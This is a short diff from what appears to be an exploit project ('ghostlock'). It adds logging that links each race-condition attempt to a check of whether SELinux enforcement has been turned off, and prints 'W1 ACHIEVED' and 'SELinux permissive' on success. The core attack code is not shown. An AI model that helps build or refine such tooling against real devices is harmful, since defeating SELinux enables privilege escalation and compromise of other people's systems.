@@ -7,6 +7,7 @@
 #include "session/victim_process.hpp"
 
 #include "attack/ops.hpp"
+#include "session/exploit_session.hpp"
 #include "support/native_resource.hpp"
 
 #include <array>
@@ -219,10 +220,19 @@ namespace ghostlock::session::victim {
         }
         const int32_t achieved = attack::check_selinux_off();
         ++verify_call;
-        pr_info("W1VERIFY attempt=%d outcome=%s check=selinux_enforce "
-                "observed=%c expected=0\n",
-                verify_call, achieved ? "achieved" : "not_achieved", observed);
+        /* pass6.8 (DIAGNOSIS13 §3): the W1 outcome is tied to the arm that
+         * delivered it (arm_id = the last fired arm at verify time), so one
+         * trace shows fire -> SYSPOST -> W1VERIFY -> W1 ACHIEVED on the same
+         * attempt (Part 2.4). verify_call preserves the pass6.3 correlation
+         * with the surrounding `w1 attempt N/M` lines. */
+        const int32_t arm_id = g_exploit_session.race.arm_id.load();
+        pr_info("W1VERIFY attempt=%d arm_id=%d verify_call=%d outcome=%s "
+                "check=selinux_enforce observed=%c expected=0\n",
+                arm_id, arm_id, verify_call, achieved ? "achieved" : "not_achieved",
+                observed);
         if (!achieved) return 0;
+        pr_success("W1 ACHIEVED arm_id=%d selinux_enforce observed=%c\n", arm_id,
+                   observed);
         pr_success("SELinux permissive\n");
         return 1;
     }
